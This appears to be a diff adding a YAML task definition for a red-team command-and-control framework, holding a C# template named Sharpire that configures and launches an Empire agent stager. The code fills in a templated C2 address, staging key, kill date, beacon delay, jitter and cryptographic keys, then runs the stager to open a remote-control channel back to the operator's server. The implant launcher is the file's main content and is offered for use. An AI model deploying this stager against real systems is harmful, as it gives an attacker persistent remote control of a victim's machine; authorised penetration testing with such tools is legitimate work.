@@ -1,0 +1,71 @@
+- Name: Sharpire
+  Aliases: []
+  Description: CSharp empire agents.
+  Author:
+    Name: Jake Krasnov
+    Handle: _Hubbl3
+    Link: https://twitter.com/_Hubbl3
+  Help:
+  Language: CSharp
+  CompatibleDotNetVersions:
+    - Net40
+    - Net45
+  Code: |
+    using System;
+
+    using Sharpire;
+
+    public static class Program
+    {
+        public static void Main()
+        {
+            try
+            {
+              string address = "{{ REPLACE_ADDRESS }}";
+              string stagingkey = "{{ REPLACE_STAGINGKEY }}";
+              string workinghours = "{{ REPLACE_WORKINGHOURS }}";
+              string profile = "{{ REPLACE_PROFILE }}";
+              string killdate = "{{ REPLACE_KILLDATE }}";
+              uint delay = {{ REPLACE_DELAY }};
+              double jitter = {{ REPLACE_JITTER }};
+              uint lostlimit = {{ REPLACE_LOSTLIMIT }};
+              string agentlanguage = "dotnet";
+              string defaultResponse = "{{ REPLACE_DEFAULTRESPONSE }}";
+              string[] arguments = { address, stagingkey, agentlanguage};
+              byte[] skbytes = new byte[] { {{ agent_private_cert_key }} };
+              byte[] pk = new byte[] { {{ agent_public_cert_key }} };
+              byte[] serverpk = new byte[] { {{ server_public_cert_key }} };
+
+              SessionInfo sessionInfo = new SessionInfo(arguments);
+              sessionInfo.SetWorkingHours(workinghours);
+              sessionInfo.SetKillDate(killdate);
+              sessionInfo.SetDefaultJitter(jitter);
+              sessionInfo.SetDefaultDelay(delay);
+              sessionInfo.SetDefaultLostLimit(lostlimit);
+              sessionInfo.SetDefaultResponse(defaultResponse);
+              sessionInfo.SetProfile(profile);
+              sessionInfo.SetPrivateKeyBytes(skbytes);
+              sessionInfo.SetPublicKeyBytes(pk);
+              sessionInfo.SetServerPublicKeyBytes(serverpk);
+
+              (new EmpireStager(sessionInfo)).Execute();
+            }
+            catch (Exception e) { Console.WriteLine( e.GetType().FullName + ": " + e.Message + Environment.NewLine + e.StackTrace); }
+        }
+    }
+  TaskingType: Assembly
+  UnsafeCompile: false
+  TokenTask: false
+  Options: []
+  ReferenceSourceLibraries:
+    - Name: Sharpire
+      Description: Sharpire is a library for C# Empire Agents.
+      Location: Sharpire\Sharpire\
+      Language: CSharp
+      CompatibleDotNetVersions:
+        - Net40
+        - Net45
+      ReferenceAssemblies: []
+      EmbeddedResources: []
+  ReferenceAssemblies: []
+  EmbeddedResources: []
